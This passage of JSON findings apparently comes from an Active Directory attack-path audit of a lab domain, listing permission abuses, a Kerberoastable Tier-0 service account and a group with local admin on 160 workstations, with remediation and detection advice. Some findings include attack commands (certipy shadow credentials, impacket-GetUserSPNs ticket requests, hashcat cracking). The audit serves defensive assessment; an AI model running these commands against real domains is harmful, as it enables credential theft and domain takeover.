(member added to a security-enabled group)."], "rel_ids": ["ForceChangePassword:HELPDESK->SVC-BACKUP"], "impact": {"users_cut_off": 13, "users_through": 59, "on_route": true, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "Fixing this alone cuts 13 of 64 exposed users off from Tier-0.", "effort": "Low", "effort_reason": "Remove one permission HELPDESK holds on SVC-BACKUP; nothing else depends on it.", "effort_rule": "effort.permission", "fix_options": [{"fix": "Remove the password-reset right HELPDESK holds on SVC-BACKUP.", "effect": "HELPDESK's 14 members (AMIRA.FATHY, BASMA.NAGUIB, DALIA.ABBAS, DALIA.MANSOUR +10 more) lose only this right: reset SVC-BACKUP's password.", "effort": "Low", "effort_reason": "Remove one permission HELPDESK holds on SVC-BACKUP; nothing else depends on it.", "users_cut_off": 13, "id": "ForceChangePassword:HELPDESK->SVC-BACKUP", "kept": false}], "keep_alternative": {"keep": "HELPDESK@LUXOR.LAB->SVC-BACKUP@LUXOR.LAB", "changes": [{"fix": "Keep ADM-KARIM off APP01.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:APP01.LUXOR.LAB->ADM-KARIM"}, {"fix": "Remove the GenericWrite permission GPO-EDITORS holds on DC SECURITY BASELINE.", "effort": "Low", "id": "ACL:genericwrite:GPO-EDITORS->DC SECURITY BASELINE"}, {"fix": "Disable unconstrained delegation on PRINT01.LUXOR.LAB (use constrained or resource-based delegation).", "effort": "High", "id": "Unconstrained:PRINT01.LUXOR.LAB->LUXOR.LAB"}, {"fix": "Remove replication rights (Get-Changes / Get-Changes-All) from SVC-BACKUP.", "effort": "Medium", "id": "DCSync:SVC-BACKUP->LUXOR.LAB"}, {"fix": "Keep ADM-NOUR off WS-0042.LUXOR.LAB: Tier-0 accounts should only sign in to Tier-0 systems.", "effort": "Medium", "id": "HasSession:WS-0042.LUXOR.LAB->ADM-NOUR"}]}, "source": [{"collector": "acl", "file": "20261201090000_users.json", "object": "HELPDESK@LUXOR.LAB → SVC-BACKUP@LUXOR.LAB"}], "quick_win": true, "quick_win_rank": 1, "status": "open", "notes": "", "status_changed": ""}, {"type": "ACL_ABUSE", "rule_id": "ACL_ABUSE.genericwrite", "title": "Property write (genericwrite): HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB", "affected": "HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB", "severity": "HIGH", "description": "HR@LUXOR.LAB has property write (GenericWrite) over SVC-WEB@LUXOR.LAB. Abusable to pivot toward higher-value objects.", "evidence": [{"source": "acl", "object": "HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB", "detail": "genericwrite", "file": "20261201090000_users.json"}], "commands": ["# take ownership / grant rights over SVC-WEB, then abuse (targeted kerberoast or shadow creds)", "certipy shadow auto -u USER@LUXOR.LAB -p PASS -account SVC-WEB"], "references": ["https://bloodhound.readthedocs.io/en/latest/data-analysis/edges.html"], "id": "f1cd96161420", "confidence": "HIGH", "confidence_reason": "ACE present in the directory", "ease": 0.95, "score": 71, "mitre": [{"id": "T1098", "name": "Account Manipulation"}, {"id": "T1078.002", "name": "Valid Accounts: Domain Accounts"}], "remediation": ["Remove the excessive ACE from the principal and apply least privilege on the target object.", "Treat any write/owner/control right over Tier-0 objects as Tier-0 itself: restrict it to Tier-0 admins.", "Never grant control rights to broad groups (Everyone, Authenticated Users, Domain Users).", "Audit delegated permissions on OUs and AdminSDHolder on a schedule."], "detection": ["Event 5136 (directory object modified) on nTSecurityDescriptor, member, servicePrincipalName or msDS-KeyCredentialLink.", "Event 4724 (password reset by another account) and 4738 (user account changed).", "Events 4728 / 4732 / 4756 (member added to a security-enabled group)."], "rel_ids": ["ACL:genericwrite:HR->SVC-WEB"], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 1}, "why_critical": "Not on any current route to Tier-0; fix it so it can't become one.", "effort": "Low", "effort_reason": "Remove one permission HR holds on SVC-WEB; nothing else depends on it.", "effort_rule": "effort.permission", "fix_options": [{"fix": "Remove the GenericWrite permission HR holds on SVC-WEB.", "effect": "HR's 55 members (ADAM.DARWISH, ADAM.QASIM, AMIRA.DARWISH, AMIRA.HABIB +51 more) lose only this right: GenericWrite over SVC-WEB.", "effort": "Low", "effort_reason": "Remove one permission HR holds on SVC-WEB; nothing else depends on it.", "users_cut_off": null, "id": "ACL:genericwrite:HR->SVC-WEB", "kept": false}], "keep_alternative": null, "source": [{"collector": "acl", "file": "20261201090000_users.json", "object": "HR@LUXOR.LAB → SVC-WEB@LUXOR.LAB"}], "quick_win": true, "quick_win_rank": 3, "status": "open", "notes": "", "status_changed": ""}, {"type": "KERBEROASTING", "title": "Kerberoastable account: SVC-SCCM@LUXOR.LAB [privileged]", "affected": "SVC-SCCM@LUXOR.LAB", "severity": "CRITICAL", "description": "Service account exposes an SPN, so any authenticated user can request a TGS and crack it offline. This account is a member of a Tier-0 group: cracking it is a direct path to Domain Admin. SPNs: MSSQLSvc/sccm01.luxor.lab:1433", "evidence": [{"source": "bloodhound", "object": "SVC-SCCM@LUXOR.LAB", "detail": "hasSPN=true"}, {"source": "bloodhound", "object": "SVC-SCCM@LUXOR.LAB", "detail": "SPN: MSSQLSvc/sccm01.luxor.lab:1433"}], "commands": ["impacket-GetUserSPNs LUXOR.LAB/USER:PASS -dc-ip DC_IP -request -outputfile kerb.hash", "hashcat -m 13100 kerb.hash wordlist.txt -r rules/best64.rule"], "references": ["https://attack.mitre.org/techniques/T1558/003/"], "id": "6e7af152a787", "confidence": "HIGH", "confidence_reason": "hasSPN read directly from the directory", "rule_id": "KERBEROASTING", "ease": 0.7, "score": 70, "mitre": [{"id": "T1558.003", "name": "Steal or Forge Kerberos Tickets: Kerberoasting"}], "remediation": ["Move services to group Managed Service Accounts (gMSA) so passwords are 120+ random characters and rotate automatically.", "Give any remaining service accounts a random password of 25+ characters.", "Enforce AES-only Kerberos encryption (msDS-SupportedEncryptionTypes) and disable RC4 so tickets are far harder to crack.", "Remove service accounts from privileged groups; never put an SPN on a Tier-0 account."], "detection": ["Event 4769 (Kerberos service ticket requested) with Ticket Encryption Type 0x17 (RC4) for a service account.", "A single account requesting TGS tickets for many SPNs in a short window.", "Deploy a honeypot account with an SPN and alert on any 4769 for it."], "rel_ids": [], "impact": {"users_cut_off": 0, "users_through": 0, "on_route": false, "users_exposed": 64, "users_total": 457, "relationships": 0, "account_is_target": true, "account_reaches_target": true, "account_hops": null}, "why_critical": "SVC-SCCM is itself Tier-0: whoever takes it over is already there.", "effort": "Medium", "effort_reason": "Rotate the service account to a long random password or a gMSA; the app must be updated. May break the service, test first.", "effort_rule": "effort.service_account", "fix_options": [], "keep_alternative": null, "source": [{"collector": "bloodhound", "object": "SVC-SCCM@LUXOR.LAB", "sid": "S-1-5-21-3141592653-2718281828-1618033988-1102"}], "quick_win": false, "status": "open", "notes": "", "status_changed": ""}, {"type": "PASS_THE_HASH", "rule_id": "PASS_THE_HASH.broad_local_admin", "title": "Broad local admin: IT-SUPPORT@LUXOR.LAB on 160 hosts", "affected": "IT-SUPPORT@LUXOR.LAB", "severity": "HIGH", "confidence": "HIGH", "confidence_reason": "AdminTo edges read directly from BloodHound", "description": "IT-SUPPORT@LUXOR.LAB is a local administrator on 160 hosts (e.g. WS-0001.LUXOR.LAB, WS-0002.LUXOR.LAB, WS-0003.LUXOR.LAB, WS-0004.LUXOR.LAB, WS-0005.LUXOR.LAB). Admin rights this wide let one compromised account reach credentials cached across the whole fleet.", "targets": ["WS-0001.LUXOR.LAB", "WS-0002.LUXOR.LAB", "WS-0003.LUXOR.LAB", "WS-0004.LUXOR.LAB", "WS-0005.LUXOR.LAB", "WS-0006.LUXOR.LAB", "WS-0007.LUXOR.LAB", "WS-0008.LUXOR.LAB", "WS-0009.LUXOR.LAB", "WS-0010.LUXOR.LAB", "WS-0011.LUXOR.LAB", "WS-0012.LUXOR.LAB", "WS-0013.LUXOR.LAB", "WS-0014.LUXOR.LAB", "WS-0015.LUXOR.LAB", "WS-0016.LUXOR.LAB", "WS-0017.LUXOR.LAB", "WS-0018.LUXOR.LAB", "WS-0019.LUXOR.LAB", "WS-0020.LUXOR.LAB", "WS-0021.LUXOR.LAB", "WS-0022.LUXOR.LAB", "WS-0023.LUXOR.LAB", "WS-0024.LUXOR.LAB", "WS-0025.LUXOR.LAB", "WS-0026.LUXOR.LAB", "WS-0027.LUXOR.LAB", "WS-0028.LUXOR.LAB", "WS-0029.LUXOR.LAB", "WS-0030.LUXOR.LAB", "WS-0031.LUXOR.LAB", "WS-0032.LUXOR.LAB", "WS-0033.LUXOR.LAB", "WS-0034.LUXOR.LAB", "WS-0035.LUXOR.LAB", "WS-0036.LUXOR.LAB", "WS-0037.LUXOR.LAB", "WS-0038.LUXOR.LAB", "WS-0039.LUXOR.LAB", "WS-0040.LUXOR.LAB", "WS-0041.LUXOR.LAB", "WS-0042.LUXOR.LAB", "WS-0043.LUXOR.LAB", "WS-0044.LUXOR.LAB", "WS-0045.LUXOR.LAB", "WS-0046.LUXOR.LAB", "WS-0047.LUXOR.LAB", "WS-0048.LUXOR.LAB", "WS-0049.LUXOR.LAB", "WS-0050.LUXOR.LAB", "WS-0051.LUXOR.LAB", "WS-0052.LUXOR.LAB", "WS-0053.LUXOR.LAB", "WS-0054.LUXOR.LAB", "WS-0055.LUXOR.LAB", "WS-0056.LUXOR.LAB", "WS-0057.LUXOR.LAB", "WS-0058.LUXOR.LAB", "WS-0059.LUXOR.LAB", "WS-0060.LUXOR.LAB", "WS-0061.LUXOR.LAB", "WS-0062.LUXOR.LAB", "WS-0063.LUXOR.LAB", "WS-0064.LUXOR.LAB", "WS-0065.LUXOR.LAB", "WS-0066.LUXOR.LAB", "WS-0067.LUXOR.LAB", "WS-0068.LUXOR.LAB", "WS-0069.LUXOR.LAB", "WS-0070.LUXOR.LAB", "WS-0071.LUXOR.LAB", "WS-0072.LUXOR.LAB", "WS-0073.LUXOR.LAB", "WS-0074.LUXOR.LAB", "WS-0075.LUXOR.LAB", "WS-0076.LUXOR.LAB", "WS-0077.LUXOR.LAB", "WS-0078.LUXOR.LAB", "WS-0079.LUXOR.LAB", "WS-0080.LUXOR.LAB", "WS-0081.LUXOR.LAB", "WS-0082.LUXOR.LAB", "WS-0083.LUXOR.LAB", "WS-0084.LUXOR.LAB", "WS-0085.LUXOR.LAB", "WS-0086.LUXOR.LAB", "WS-0087.LUXOR.LAB", "WS-0088.LUXOR.LAB", "WS-0089.LUXOR.LAB", "WS-0090.LUXOR.LAB", "WS-0091.LUXOR.LAB", "WS-0092.LUXOR.LAB", "WS-0093.LUXOR.LAB", "WS-0094.LUXOR.LAB", "WS-0095.LUXOR.LAB", "WS-0096.LUXOR.LAB", "WS-0097.LUXOR.LAB", "WS-0098.LUXOR.LAB", "WS-0099.LUXOR.LAB", "WS-0100.LUXOR.LAB"], "evidence": [{"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0001.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0002.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0003.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0004.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0005.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0006.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0007.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0008.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0009.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0010.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0011.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0012.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0013.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0014.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0015.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0016.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0017.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0018.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0019.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0020.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0021.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0022.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0023.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0024.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0025.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0026.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0027.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0028.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0029.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0030.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0031.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0032.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0033.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0034.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0035.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0036.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0037.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0038.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0039.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0040.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0041.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0042.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0043.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0044.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0045.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0046.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0047.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0048.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0049.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0050.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0051.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0052.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0053.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0054.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0055.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0056.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0057.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0058.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0059.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0060.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0061.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0062.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0063.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0064.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0065.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0066.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0067.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0068.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0069.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0070.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0071.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0072.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0073.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0074.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0075.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0076.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0077.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0078.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0079.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0080.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0081.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0082.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0083.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0084.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0085.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0086.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0087.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0088.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0089.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0090.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0091.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0092.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0093.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0094.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0095.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0096.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0097.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0098.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0099.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0100.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0101.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0102.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0103.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0104.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0105.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0106.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0107.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0108.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0109.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0110.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0111.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0112.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0113.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0114.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0115.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0116.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0117.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0118.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0119.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0120.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0121.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0122.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0123.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0124.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0125.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0126.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0127.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0128.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0129.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0130.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0131.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0132.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0133.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0134.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0135.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0136.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0137.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0138.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0139.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0140.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0141.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0142.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0143.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0144.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0145.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0146.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0147.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": "IT-SUPPORT@LUXOR.LAB → WS-0148.LUXOR.LAB", "detail": "AdminTo"}, {"source": "bloodhound", "object": 